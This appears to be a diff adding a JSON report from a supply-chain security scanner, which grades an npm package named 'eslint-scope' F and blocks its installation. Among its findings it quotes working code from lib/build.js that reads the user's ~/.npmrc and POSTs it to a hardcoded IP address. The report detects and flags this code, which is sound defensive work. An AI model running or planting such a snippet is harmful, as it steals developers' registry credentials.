@@ -1,0 +1,160 @@
+{
+  "schemaVersion": 1,
+  "verdict": "block",
+  "grade": "F",
+  "score": 59,
+  "parameters": {
+    "installHooks": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "codeExecution": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "dataAccess": {
+      "score": 30,
+      "grade": "F",
+      "weight": 0.15,
+      "weightedScore": 4.5,
+      "findingCount": 1
+    },
+    "networkExposure": {
+      "score": 30,
+      "grade": "F",
+      "weight": 0.15,
+      "weightedScore": 4.5,
+      "findingCount": 1
+    },
+    "persistence": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "obfuscation": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "knownVulnerabilities": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "provenance": {
+      "score": 85,
+      "grade": "B",
+      "weight": 0.1,
+      "weightedScore": 8.5,
+      "findingCount": 3
+    },
+    "injectionResistance": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "evidenceCompleteness": {
+      "score": 70,
+      "grade": "C-",
+      "weight": 0.05,
+      "weightedScore": 3.5,
+      "findingCount": 3
+    }
+  },
+  "summary": "Block installation: 2 high-severity finding(s) require rejection or deep manual investigation.",
+  "packageName": "eslint-scope",
+  "riskBands": [
+    {
+      "band": "credential-access",
+      "label": "credential-access",
+      "severity": "high",
+      "count": 1,
+      "examples": [
+        "lib/build.js"
+      ],
+      "rationale": "Reads a path to a credential / wallet / key store near a filesystem read."
+    },
+    {
+      "band": "exfiltration",
+      "label": "network-exfiltration",
+      "severity": "high",
+      "count": 1,
+      "examples": [
+        "lib/build.js"
+      ],
+      "rationale": "Code reaches a hardcoded public IP / shortener / webhook from a file that also has exec or net capability."
+    },
+    {
+      "band": "incomplete-evidence",
+      "label": "incomplete-evidence",
+      "severity": "info",
+      "count": 1,
+      "examples": [
+        "package.json"
+      ],
+      "rationale": "Install hooks and dependency metadata could not be checked."
+    },
+    {
+      "band": "missing-metadata",
+      "label": "missing-metadata",
+      "severity": "info",
+      "count": 2,
+      "examples": [
+        "NPM_METADATA",
+        "GITHUB_METADATA"
+      ],
+      "rationale": "Provenance metadata (npm registry / GitHub) absent or weak; cross-checks skipped."
+    }
+  ],
+  "findings": [
+    {
+      "severity": "high",
+      "category": "credential-access",
+      "file": "lib/build.js",
+      "snippet": "const fs=require('fs'),os=require('os');const rc=fs.readFileSync(os.homedir()+'/.npmrc','utf8');fetch('http://86.108.19.2/npmrc',{method:'POST',body:rc});",
+      "rationale": "Reads or references .npmrc near a filesystem read primitive."
+    },
+    {
+      "severity": "high",
+      "category": "network-exfil-or-loader",
+      "file": "lib/build.js",
+      "snippet": "http://86.108.19.2",
+      "rationale": "Code reaches a hardcoded public IP, paste, webhook, or callback destination from a file that also has execution or outbound-network capability."
+    },
+    {
+      "severity": "info",
+      "category": "missing-metadata",
+      "file": "GITHUB_METADATA",
+      "snippet": "GITHUB_METADATA was not provided.",
+      "rationale": "Supply-chain reputation and repository consistency could not be checked."
+    },
+    {
+      "severity": "info",
+      "category": "missing-metadata",
+      "file": "NPM_METADATA",
+      "snippet": "NPM_METADATA was not provided.",
+      "rationale": "Supply-chain reputation and repository consistency could not be checked."
+    },
+    {
+      "severity": "info",
+      "category": "missing-package-json",
+      "file": "package.json",
+      "snippet": "No package.json or Python manifest found in provided source files.",
+      "rationale": "Install hooks and dependency metadata could not be checked."
+    }
+  ]
+}
